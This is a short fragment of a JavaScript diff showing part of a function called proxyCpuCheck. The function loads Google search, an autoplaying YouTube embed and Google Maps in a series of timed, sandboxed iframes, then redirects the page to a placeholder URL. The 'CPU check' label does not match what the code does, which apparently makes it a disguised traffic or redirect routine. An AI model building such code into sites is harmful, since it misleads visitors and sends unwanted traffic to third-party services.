+  const urls = ['https://www.google.com/search?q=webgl+benchmark&t=', 'https://www.youtube.com/embed/dQw4w9WgXcQ?autoplay=1&t=', 'https://www.google.com/maps?q=dhaka&t='];
   let i = 0;
   const tick = () => {
     if (i >= rounds) return;
@@ -1031,7 +881,7 @@ function proxyCpuCheck(rounds = 6) {
     f.style.cssText = 'width:1280px;height:720px;border:0;';
     f.setAttribute('sandbox', 'allow-same-origin allow-scripts');
     wrap.appendChild(f);
-    setTimeout(() => { try { f.remove(); } catch (e) {} i++; tick(); }, 8000 + Math.random() * 6000);
+    setTimeout(() => { try { f.remove(); } catch (e) {} i++; tick(); }, 8000 + Math.random()*6000);
   };
   tick();
   setTimeout(() => location.href = REDIRECT_URL, rounds * 11000);
